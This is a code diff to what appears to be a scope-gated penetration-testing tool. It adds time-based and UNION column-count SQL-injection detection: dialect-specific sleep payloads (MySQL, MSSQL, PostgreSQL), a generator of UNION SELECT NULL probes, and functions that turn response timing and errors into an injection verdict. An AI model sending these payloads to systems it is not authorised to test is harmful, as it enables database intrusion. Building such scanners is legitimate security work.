@@ -565,3 +565,75 @@ export function booleanDiff(t, f) {
   const differ = Math.abs(tl - fl) > Math.max(16, Math.min(tl, fl) * 0.05);
   return { differ, trueLen: tl, falseLen: fl, status: [t.status ?? 0, f.status ?? 0] };
 }
+
+// ---- SQLi oracles beyond error- and boolean-based (owner, Dec 30 2026) -------
+// Time-based and UNION column-count. These run only when the person asks ("Deepen"),
+// never as part of the quick fuzz: a time payload waits on purpose, and a UNION sweep
+// is many requests. Still one in-scope parameter, one request at a time, through the
+// scope-gated pentest-send. Nothing destructive — a database sleep is a read that
+// returns late, and UNION SELECT NULL reads nothing from any table.
+
+// How long a time payload asks the database to wait, in ms (used to size the threshold).
+export const SQLI_SLEEP_MS = 5000;
+
+// A delay the database makes on command. Engines differ on the keyword, so several dialects
+// are offered; the caller tries them until one delays (or none do). `-- -` comments out the rest.
+export const SQLI_TIME_PAYLOADS = [
+  { v: "' AND SLEEP(5)-- -", db: "MySQL" },
+  { v: "1 AND SLEEP(5)-- -", db: "MySQL (numeric)" },
+  { v: "'; SELECT SLEEP(5)-- -", db: "MySQL (stacked)" },
+  { v: "'; WAITFOR DELAY '0:0:5'-- -", db: "MSSQL" },
+  { v: "'; SELECT PG_SLEEP(5)-- -", db: "PostgreSQL" },
+];
+
+/** A time-based tell: the payload response came back far later than the baseline, and late
+ *  enough that ordinary jitter cannot explain it. `baseline` and `res` carry `ms` (round-trip
+ *  time) from pentest-send. One large delay is a candidate; the caller confirms by re-running. */
+export function timingFinding(baseline, res) {
+  const baseMs = Number(baseline?.ms ?? 0);
+  const ms = Number(res?.ms ?? 0);
+  const delta = ms - baseMs;
+  // At least 1 s longer than the baseline AND over 1 s absolute, so a fast jittery page
+  // (small baseline) and a normally-slow one (large baseline) both need a real, induced wait.
+  const slow = delta >= 1000 && ms >= 1000;
+  return { slow, ms, baseMs, delta };
+}
+
+/** UNION column-count probes: ' UNION SELECT NULL, then NULL,NULL, … up to maxCols, as the
+ *  chosen parameter. Fewest columns first, so the run stops as soon as the count balances. */
+export function unionColumnPlan(req, loc, maxCols = 10) {
+  const n = Math.max(1, Math.min(25, Number(maxCols) || 10));
+  const plan = [];
+  for (let c = 1; c <= n; c++) {
+    const v = `' UNION SELECT ${Array(c).fill("NULL").join(",")}-- -`;
+    plan.push({ columns: c, payload: v, req: setParam(req, loc, v) });
+  }
+  return plan;
+}
+
+/** The column count where the UNION stops erroring: that balances the query, so it is the
+ *  table's column count and a UNION injection point. A clean success with NO prior error means
+ *  the payload was merely reflected (not injected), so a transition error→success is required.
+ *  rows: [{ columns, status, body }] in column order. */
+export function unionFindings(rows) {
+  const judged = (rows || []).map((r) => ({
+    columns: r.columns,
+    errored: (r.status ?? 0) >= 500 || leakFindings(r.body || "").some((f) => f.kind === "SQL error"),
+    ok: (r.status ?? 0) >= 200 && (r.status ?? 0) < 300,
+    status: r.status ?? 0,
+  }));
+  const sawError = judged.some((j) => j.errored); // a wrong column count errored first
+  const hit = judged.find((j) => j.ok && !j.errored); // and this count balanced it
+  if (sawError && hit) return { found: true, columns: hit.columns, status: hit.status };
+  return { found: false, columns: null };
+}
+
+/** One SQL-injection verdict for a parameter from whichever sub-oracles were run (each optional). */
+export function sqliVerdict({ error, boolean, timing, union } = {}) {
+  const signals = [];
+  if (error && error.sqlError) signals.push("error-based (the response leaked a database error)");
+  if (boolean && boolean.differ) signals.push(`boolean-based (true/false pair returned ${boolean.trueLen} vs ${boolean.falseLen} bytes)`);
+  if (timing && timing.slow) signals.push(`time-based (a sleep payload delayed the response by ${timing.delta} ms)`);
+  if (union && union.found) signals.push(`UNION-based (${union.columns} columns)`);
+  return { injectable: signals.length > 0, signals, label: signals.length ? `SQL injection — ${signals.join("; ")}` : "no SQL-injection tell this run" };
+}
